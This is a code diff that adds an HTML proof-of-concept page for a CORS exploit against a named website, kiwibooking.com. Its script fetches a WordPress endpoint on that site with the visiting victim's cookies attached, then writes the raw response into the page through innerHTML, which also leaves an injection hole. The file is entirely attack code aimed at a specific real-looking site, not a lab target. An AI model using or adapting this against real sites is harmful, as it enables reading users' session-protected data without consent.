@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>CORS Exploit PoC - kiwibooking.com</title>
+</head>
+<body>
+  <h2>CORS Exploit Test for kiwibooking.com</h2>
+  <p>Fetching data with victim's cookies...</p>
+
+  <script>
+    fetch("https://kiwibooking.com/wp-json/oembed/1.0/embed?url=https://kiwibooking.com/about/", {
+      credentials: "include"
+    })
+      .then(response => {
+        if (!response.ok) {
+          throw new Error("Request failed: " + response.status);
+        }
+        return response.text();
+      })
+      .then(data => {
+        document.body.innerHTML += "<h3>Response:</h3><pre>" + data + "</pre>";
+      })
+      .catch(error => {
+        document.body.innerHTML += "<p style='color:red;'>Error: " + error.message + "</p>";
+        console.error(error);
+      });
+  </script>
+</body>
+</html>
